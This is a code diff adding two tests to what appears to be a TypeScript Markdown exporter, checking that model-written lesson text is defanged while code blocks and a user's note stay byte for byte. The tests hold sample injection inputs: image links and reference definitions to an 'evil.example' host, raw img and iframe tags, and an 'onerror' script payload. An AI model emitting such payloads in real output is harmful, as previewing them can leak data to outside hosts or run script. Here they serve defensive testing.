@@ -44,6 +44,30 @@ test('the text has the title, the Test me result, the code in a fence it cannot 
   assert.doesNotMatch(lessonMarkdown(lesson()), /## Your note/);
 });
 
+test('model-written text can never load an image or run HTML when a Markdown app previews the file', () => {
+  const explanation = [
+    'Look: ![x](https://evil.example/p?d=1 "t") and ![y][r] and ![z]',
+    '[r]: https://evil.example/q',
+    '<img src="https://evil.example/z"> <iframe src=//evil.example>',
+    '``<img src="https://evil.example/unclosed">`',
+  ].join('\n');
+  const text = lessonMarkdown(lesson({ conceptLabel: '<img src=x onerror=1> ![t](https://evil.example/t)', explanation, code: '' }));
+  assert.doesNotMatch(text, /!\[/, 'no image syntax left');
+  assert.doesNotMatch(text, /<(img|iframe)/i, 'no raw HTML tags left');
+  assert.doesNotMatch(text, /^ {0,3}\[r\]:/m, 'no live reference definition');
+  assert.match(text, /x \(https:\/\/evil\.example\/p\?d=1\) and y \[r\] and z/, 'the URL is still readable as text');
+  assert.match(text, /^# &lt;img src=x onerror=1> t \(https:\/\/evil\.example\/t\)\n/);
+});
+
+test('code inside an explanation and the person\'s own note are written byte for byte', () => {
+  const block = ['```html', '<div>![a](b)</div>', '```'].join('\n');
+  const explanation = `Before \`<b>![c](d)</b>\` inline.\n\n${block}\n\n~~~~\n<p>\n~~~~\nAfter <i>.`;
+  const note = 'My note keeps <kbd>Ctrl</kbd> and ![me](local.png)';
+  const text = lessonMarkdown(lesson({ explanation, note }));
+  assert.ok(text.includes(`Before \`<b>![c](d)</b>\` inline.\n\n${block}\n\n~~~~\n<p>\n~~~~\nAfter &lt;i>.`));
+  assert.ok(text.includes(`## Your note\n\n${note}\n`));
+});
+
 const made: string[] = [];
 function folder(): string {
   const dir = mkdtempSync(path.join(tmpdir(), 'unvibe-library-md-'));
